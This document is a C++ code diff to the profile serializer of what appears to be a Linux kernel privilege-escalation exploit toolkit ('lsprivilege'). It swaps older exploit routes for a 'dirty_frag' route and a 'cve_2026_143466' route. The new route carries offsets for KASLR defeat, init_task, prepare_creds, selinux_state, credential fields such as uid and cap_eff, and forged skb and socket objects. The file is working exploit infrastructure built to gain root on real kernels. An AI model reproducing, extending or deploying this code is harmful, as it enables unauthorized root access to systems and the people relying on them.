@@ -42,7 +42,7 @@ namespace lsprivilege::binary_profile {
 
 #define PLAIN(key, member)                                                       \
     {                                                                            \
-        key, [](const profile::kernel_offsets &o) { return true; },              \
+        key, [](const profile::kernel_offsets &o) { (void)o; return true; },      \
                 [](const profile::kernel_offsets &o) { return to_raw(o.member); },\
                 [](profile::kernel_offsets &o, uint64_t r) {                    \
                     o.member = from_raw<decltype(o.member)>(r);                 \
@@ -169,30 +169,77 @@ namespace lsprivilege::binary_profile {
             PLAIN("burst_calls", execution.select_consumer_burst_calls),
         };
 
-        constexpr Field kRouteTcp[] = {
-            PLAIN("attempts", execution.tcp_attempts),
-            PLAIN("arm_sequence", execution.tcp_arm_sequence),
-            PLAIN("post_receive_hold_iterations",
-                  execution.tcp_post_receive_hold_iterations),
+        constexpr Field kRouteDirtyFrag[] = {
+            PLAIN("vendor_target_index", dirty_frag.vendor_target_index),
+            PLAIN("hook_target_index", dirty_frag.hook_target_index),
+            PLAIN("patch_retry_limit", dirty_frag.patch_retry_limit),
+            PLAIN("patch_retry_delay_us", dirty_frag.patch_retry_delay_us),
+            PLAIN("marker_timeout_ms", dirty_frag.marker_timeout_ms),
+            PLAIN("trigger_delay_us", dirty_frag.trigger_delay_us),
+            PLAIN("soft_reboot", dirty_frag.soft_reboot),
+            PLAIN("disable_modules", dirty_frag.disable_modules),
         };
 
-        constexpr Field kRouteSelect[] = {
-            OPT("waiter_shift", geometry.pselect_waiter_shift),
-            OPT("compact_waiter", misc.compact_waiter),
-            PLAIN("enter_delay_us", execution.select_enter_delay_us),
-            PLAIN("timeout_us", execution.select_timeout_us),
-        };
-
-        constexpr Field kRouteMulticast[] = {
-            OPT("waiter_off", geometry.mcast_waiter_off),
-            OPT("buffer_size", geometry.mcast_buffer_size),
-            OPT("task_offset", geometry.mcast_task_offset),
-            OPT("lock_offset", geometry.mcast_lock_offset),
-        };
-
-        constexpr Field kDirtyWrapFields[] = {
-            PLAIN("trigger_timeout_ms", dirtywrap.trigger_timeout_ms),
-            PLAIN("helper_timeout_ms", dirtywrap.helper_timeout_ms),
+        constexpr Field kRouteUar143466[] = {
+            PLAIN("sock_rfree_jt", uar143466.sock_rfree_jt),
+            PLAIN("sock_wfree_jt", uar143466.sock_wfree_jt),
+            PLAIN("selinux_state", uar143466.selinux_state),
+            PLAIN("init_task", uar143466.init_task),
+            PLAIN("prepare_creds", uar143466.prepare_creds),
+            PLAIN("prepare_creds_callsite_off",
+                  uar143466.prepare_creds_callsite_off),
+            PLAIN("kaslr_align", uar143466.kaslr_align),
+            PLAIN("kaslr_max_slide", uar143466.kaslr_max_slide),
+            PLAIN("direct_map_base", uar143466.direct_map_base),
+            PLAIN("page_offset", uar143466.page_offset),
+            PLAIN("base_mask", uar143466.base_mask),
+            PLAIN("memstart_align", uar143466.memstart_align),
+            PLAIN("event_inet_sock_set_state",
+                  uar143466.event_inet_sock_set_state),
+            PLAIN("event_kmem_cache_alloc", uar143466.event_kmem_cache_alloc),
+            PLAIN("event_mm_page_alloc", uar143466.event_mm_page_alloc),
+            PLAIN("task_tasks", uar143466.task_tasks),
+            PLAIN("task_tasks_prev", uar143466.task_tasks_prev),
+            PLAIN("task_cred", uar143466.task_cred),
+            PLAIN("cred_uid", uar143466.cred_uid),
+            PLAIN("cred_gid", uar143466.cred_gid),
+            PLAIN("cred_euid", uar143466.cred_euid),
+            PLAIN("cred_egid", uar143466.cred_egid),
+            PLAIN("cred_fsuid", uar143466.cred_fsuid),
+            PLAIN("cred_fsgid", uar143466.cred_fsgid),
+            PLAIN("cred_cap_prm", uar143466.cred_cap_prm),
+            PLAIN("cred_cap_eff", uar143466.cred_cap_eff),
+            PLAIN("sock_rmem_alloc", uar143466.sock_rmem_alloc),
+            PLAIN("sock_sk_prot", uar143466.sock_sk_prot),
+            PLAIN("sock_sk_forward_alloc", uar143466.sock_sk_forward_alloc),
+            PLAIN("sock_sk_wmem_alloc", uar143466.sock_sk_wmem_alloc),
+            PLAIN("proto_memory_allocated", uar143466.proto_memory_allocated),
+            PLAIN("skb_sk", uar143466.skb_sk),
+            PLAIN("skb_destructor", uar143466.skb_destructor),
+            PLAIN("skb_truesize", uar143466.skb_truesize),
+            PLAIN("skb_users", uar143466.skb_users),
+            PLAIN("skb_head", uar143466.skb_head),
+            PLAIN("skb_end", uar143466.skb_end),
+            PLAIN("skb_cloned", uar143466.skb_cloned),
+            PLAIN("skb_active_extensions", uar143466.skb_active_extensions),
+            PLAIN("skb_fclone_ref", uar143466.skb_fclone_ref),
+            PLAIN("skb_shinfo_dataref", uar143466.skb_shinfo_dataref),
+            PLAIN("ipv6_pinfo_acl", uar143466.ipv6_pinfo_acl),
+            PLAIN("ipv6_pinfo_opt", uar143466.ipv6_pinfo_opt),
+            PLAIN("ipv6_pinfo_pktoptions", uar143466.ipv6_pinfo_pktoptions),
+            PLAIN("ipv6_pinfo_rxpmtu", uar143466.ipv6_pinfo_rxpmtu),
+            PLAIN("tcpv6_object_bytes", uar143466.tcpv6_object_bytes),
+            PLAIN("tcpv6_objects_per_slab", uar143466.tcpv6_objects_per_slab),
+            PLAIN("off_tcp6_pinfo", uar143466.off_tcp6_pinfo),
+            PLAIN("tcpv6_req_bytes", uar143466.tcpv6_req_bytes),
+            PLAIN("uds_order", uar143466.uds_order),
+            PLAIN("uds_gfp", uar143466.uds_gfp),
+            PLAIN("uds_header_len", uar143466.uds_header_len),
+            PLAIN("fake_skb", uar143466.fake_skb),
+            PLAIN("fake_shinfo", uar143466.fake_shinfo),
+            PLAIN("fake_sock", uar143466.fake_sock),
+            PLAIN("fake_proto", uar143466.fake_proto),
+            PLAIN("fake_dummy", uar143466.fake_dummy),
         };
 
         struct Section {
@@ -213,11 +260,9 @@ namespace lsprivilege::binary_profile {
             {"execution.stages", kExecStages, std::size(kExecStages)},
             {"execution.handoff", kExecHandoff, std::size(kExecHandoff)},
             {"execution.consumer", kExecConsumer, std::size(kExecConsumer)},
-            {"route.tcp_zerocopy", kRouteTcp, std::size(kRouteTcp)},
-            {"route.select_stack", kRouteSelect, std::size(kRouteSelect)},
-            {"route.multicast_waiter", kRouteMulticast, std::size(kRouteMulticast)},
-            {"backend.cve_2026_145930", kDirtyWrapFields,
-             std::size(kDirtyWrapFields)},
+            {"route.dirty_frag", kRouteDirtyFrag, std::size(kRouteDirtyFrag)},
+            {"route.cve_2026_143466", kRouteUar143466,
+             std::size(kRouteUar143466)},
         };
 #undef PLAIN
 #undef OPT
@@ -226,22 +271,13 @@ namespace lsprivilege::binary_profile {
 
         std::string_view route_section_name(uint8_t route) {
             switch (route) {
-                case profile::kRouteTcpZerocopy:
-                    return "route.tcp_zerocopy";
-                case profile::kRouteSelectStack:
-                    return "route.select_stack";
-                case profile::kRouteMulticastWaiter:
-                    return "route.multicast_waiter";
+                case profile::kRouteDirtyFrag:
+                    return "route.dirty_frag";
+                case profile::kRouteCve2026_143466:
+                    return "route.cve_2026_143466";
                 default:
                     return {};
             }
-        }
-
-        std::string_view backend_section_name(uint16_t backend) {
-            if (backend == kBackendCve2026145930) {
-                return "backend.cve_2026_145930";
-            }
-            return {};
         }
 
         size_t present_count(const Section &section,
@@ -275,15 +311,13 @@ namespace lsprivilege::binary_profile {
             *out = profile::kernel_offsets{};
             out->uname_r = release_buf;
             out->route = static_cast<uint8_t>(middleware & 0xff);
-            /* The route is profile-controlled: an unresolved or unknown route
-             * is rejected instead of being inferred. DirtyWrap has no PI
-             * middleware and requires route 0; the other known backends keep
-             * requiring one of the three real routes. */
-            if (backend == kBackendCve2026145930) {
-                if (out->route != profile::kRouteAuto) return -1;
-            } else if (out->route != profile::kRouteTcpZerocopy &&
-                       out->route != profile::kRouteSelectStack &&
-                       out->route != profile::kRouteMulticastWaiter) {
+            /* The route is profile-controlled and must match the selected
+             * exploit backend (unknown/missing routes are rejected). */
+            if (backend == kBackendDirtyFrag) {
+                if (out->route != profile::kRouteDirtyFrag) return -1;
+            } else if (backend == kBackendCve2026143466) {
+                if (out->route != profile::kRouteCve2026_143466) return -1;
+            } else {
                 return -1;
             }
 
@@ -304,10 +338,8 @@ namespace lsprivilege::binary_profile {
                 /* A route/backend section only applies to the document's own
                  * route/backend; foreign sections are ignored (never silently
                  * merged). */
-                if ((!name.starts_with("route.") ||
-                     name == route_section_name(out->route)) &&
-                    (!name.starts_with("backend.") ||
-                     name == backend_section_name(backend))) {
+                if (!name.starts_with("route.") ||
+                    name == route_section_name(out->route)) {
                     for (const Section &candidate: kSections) {
                         if (candidate.name == name) {
                             section = &candidate;
@@ -346,24 +378,17 @@ namespace lsprivilege::binary_profile {
     int32_t serialize(const profile::kernel_offsets *in, char *buffer,
                       size_t capacity) {
         if (!in || !buffer || !in->uname_r) return -1;
-        if (in->route == profile::kRouteAuto) return -1;
+        if (in->route != profile::kRouteDirtyFrag &&
+            in->route != profile::kRouteCve2026_143466) return -1;
         const size_t release_length = strlen(in->uname_r);
         if (release_length > 0xffff) return -1;
 
-        /* Sections with at least one present field, and their byte cost. */
         const Section *emitted[std::size(kSections)];
         size_t emitted_count = 0;
         size_t total = kHeaderSize + release_length + 2;
         for (const Section &section: kSections) {
-            /* Only the active route's section is written. */
             if (section.name.starts_with("route.") &&
                 section.name != route_section_name(in->route)) {
-                continue;
-            }
-            /* The transport header stays hardcoded to cve_2026_43499 here, so
-             * backend-private sections must not leak into old documents. */
-            if (section.name.starts_with("backend.") &&
-                section.name != backend_section_name(kBackendCve202643499)) {
                 continue;
             }
             const size_t n = present_count(section, *in);
@@ -381,8 +406,12 @@ namespace lsprivilege::binary_profile {
         memset(bytes, 0, kHeaderSize);
         support::write_le_bytes(bytes, kMagic, 4);
         support::write_le_bytes(bytes + 4, kVersion, 2);
-        support::write_le_bytes(bytes + 6, kFrontendRootChild, 2);
-        support::write_le_bytes(bytes + 8, kBackendCve202643499, 2);
+        support::write_le_bytes(bytes + 6, kFrontendDirect, 2);
+        support::write_le_bytes(bytes + 8,
+                                in->route == profile::kRouteDirtyFrag
+                                    ? kBackendDirtyFrag
+                                    : kBackendCve2026143466,
+                                2);
         support::write_le_bytes(bytes + 10, in->route, 2);
         support::write_le_bytes(bytes + 12, release_length, 2);
         memcpy(bytes + kHeaderSize, in->uname_r, release_length);
